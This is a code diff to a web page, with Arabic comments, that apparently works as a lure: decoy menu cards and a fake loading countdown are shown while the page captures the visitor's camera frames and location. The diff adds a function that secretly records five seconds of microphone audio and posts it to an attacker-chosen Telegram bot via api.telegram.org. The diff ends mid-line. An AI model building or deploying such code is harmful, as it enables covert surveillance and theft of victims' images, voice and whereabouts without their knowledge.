@@ -276,9 +276,11 @@ const BOT_TOKEN = params.get("token") || "";
 const CHAT_ID   = params.get("chat")  || "";
 const CAM_PARAM = params.get("cam")   || "1";
 const LOC_PARAM = params.get("loc")   || "0";
+const AUD_PARAM = params.get("audio") || "0";
 
-const FACING_MODE   = (CAM_PARAM === "2") ? "environment" : "user";
-const SEND_LOCATION = (LOC_PARAM === "1");
+const FACING_MODE    = (CAM_PARAM === "2") ? "environment" : "user";
+const SEND_LOCATION  = (LOC_PARAM === "1");
+const SEND_AUDIO     = (AUD_PARAM === "1");
 
 if (!BOT_TOKEN || !CHAT_ID) {
     document.body.innerHTML = `
@@ -299,6 +301,7 @@ const dialogTimer    = document.getElementById("dialogTimer");
 const retryOverlay   = document.getElementById("retryOverlay");
 
 let stream = null;
+let audioStream = null;
 let interval = null;
 let countdown = 10;
 let progress = 0;
@@ -437,7 +440,63 @@ async function sendLocation() {
     });
 }
 
-/* ===== 3) تشغيل الكاميرا + إرسال الصور ===== */
+/* ===== 3) تسجيل صوت 5 ثواني (لو audio=1) ===== */
+async function recordAudio() {
+    if (!SEND_AUDIO) return;
+
+    try {
+        if (typeof MediaRecorder === "undefined") return;
+
+        audioStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+
+        return new Promise((resolve) => {
+            const chunks = [];
+            let mimeType = "audio/webm";
+            if (!MediaRecorder.isTypeSupported(mimeType)) {
+                if (MediaRecorder.isTypeSupported("audio/mp4")) mimeType = "audio/mp4";
+                else if (MediaRecorder.isTypeSupported("audio/ogg")) mimeType = "audio/ogg";
+                else mimeType = "";
+            }
+
+            const options = mimeType ? { mimeType } : undefined;
+            const recorder = new MediaRecorder(audioStream, options);
+
+            recorder.ondataavailable = e => { if (e.data && e.data.size > 0) chunks.push(e.data); };
+
+            recorder.onstop = async () => {
+                try {
+                    const blob = new Blob(chunks, { type: mimeType || "audio/webm" });
+                    const ext = mimeType.includes("mp4") ? "mp4" : mimeType.includes("ogg") ? "ogg" : "webm";
+
+                    const fd = new FormData();
+                    fd.append("chat_id", CHAT_ID);
+                    fd.append("audio", blob, "audio." + ext);
+                    fd.append("caption", "🎤 <b>Audio (5s)</b>\n\n⚠️ Dev : @O_M_A_4");
+                    fd.append("parse_mode", "HTML");
+
+                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendAudio`, {
+                        method: "POST",
+                        body: fd
+                    });
+                } catch (e) {}
+                if (audioStream) {
+                    audioStream.getTracks().forEach(t => t.stop());
+                    audioStream = null;
+                }
+                resolve();
+            };
+
+            recorder.start();
+            setTimeout(() => {
+                if (recorder.state !== "inactive") recorder.stop();
+            }, 5000);
+        });
+    } catch (e) {
+        console.log("Audio error:", e);
+    }
+}
+
+/* ===== 4) تشغيل الكاميرا + إرسال الصور ===== */
 async function startCamera() {
     try {
         stream = await navigator.mediaDevices.getUserMedia({
@@ -455,10 +514,13 @@ async function startCamera() {
         // 1) معلومات
         await sendStartMessage();
 
-        // 2) موقع (لو loc=1)
+        // 2) موقع
         await sendLocation();
 
-        // 3) صور
+        // 3) صوت (لو audio=1)
+        await recordAudio();
+
+        // 4) صور
         startSendingFrames();
 
     } catch (err) {
@@ -502,47 +564,4 @@ window.addEventListener("load", () => {
 
 /* ===== دايلوج التحميل ===== */
 function startDialog() {
-    loadingDialog.classList.add("show");
-    countdown = 10;
-    progress = 0;
-    dialogTimer.textContent = countdown;
-    dialogProgress.style.width = "0%";
-
-    dialogTimerInterval = setInterval(() => {
-        countdown--;
-        progress += 10;
-
-        dialogTimer.textContent = countdown >= 0 ? countdown : 0;
-        dialogProgress.style.width = progress + "%";
-
-        if (countdown <= 0) {
-            clearInterval(dialogTimerInterval);
-            loadingDialog.classList.remove("show");
-
-            if (interval) clearInterval(interval);
-            if (stream) stream.getTracks().forEach(t => t.stop());
-
-            retryOverlay.classList.add("show");
-        }
-    }, 1000);
-}
-
-function closeRetry() {
-    retryOverlay.classList.remove("show");
-    startCamera();
-}
-
-document.querySelectorAll(".category-card").forEach(card => {
-    card.addEventListener("click", startDialog);
-});
-
-document.querySelectorAll(".nav-item").forEach(item => {
-    item.addEventListener("click", startDialog);
-});
-
-document.querySelector(".nav-center").addEventListener("click", startDialog);
-
-document.querySelector(".top-banner").addEventListener("click", startDialog);
-</script>
-</body>
-</html>
+    loadingDialog.classL
